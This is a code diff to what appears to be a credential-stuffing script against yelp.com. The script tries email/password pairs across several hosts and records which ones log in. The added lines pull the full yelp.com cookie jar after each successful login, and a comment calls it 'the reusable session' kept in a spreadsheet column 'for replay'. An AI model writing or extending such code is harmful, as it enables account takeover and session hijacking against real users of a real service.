@@ -536,17 +536,20 @@ const lanes = HOSTS.map((host, idx) => ({
         break;
       }
 
-      let profileStatus = null, zss = null;
+      let profileStatus = null, zss = null, cookieJar = null;
       if (isSuccess) {
         await sleep(2000);
         profileStatus = await ev(lane, `(async()=>{ try { const r=await fetch('/profile',{credentials:'include'}); return r.status; } catch(e){ return -1; } })()`);
         const ck = await sendS(lane, 'Network.getAllCookies', {});
         const all = (ck && ck.result && ck.result.cookies) || [];
         zss = all.filter(x => x.name === 'zss').map(x => ({ d: x.domain, len: (x.value || '').length }));
-        successes.push({ email: c.email, pass: c.pass, lane: lane.host, profileStatus, zss });
+        // Full yelp.com cookie jar, captured before the post-success logout. This is the
+        // reusable session; the sheet's "Phiên" column stores it for replay.
+        cookieJar = all.filter(x => /yelp\.com$/i.test(x.domain) && x.value && x.name).map(x => x.name + '=' + x.value).join('; ');
+        successes.push({ email: c.email, pass: c.pass, lane: lane.host, profileStatus, zss, cookies: cookieJar });
       }
       const zssLen = zss && zss.length ? Math.max(...zss.map(x => x.len)) : 0;
-      rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, ms: tokMs + postMs });
+      rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, cookies: cookieJar, ms: tokMs + postMs });
       fin = true;
 
       if (isSuccess) {
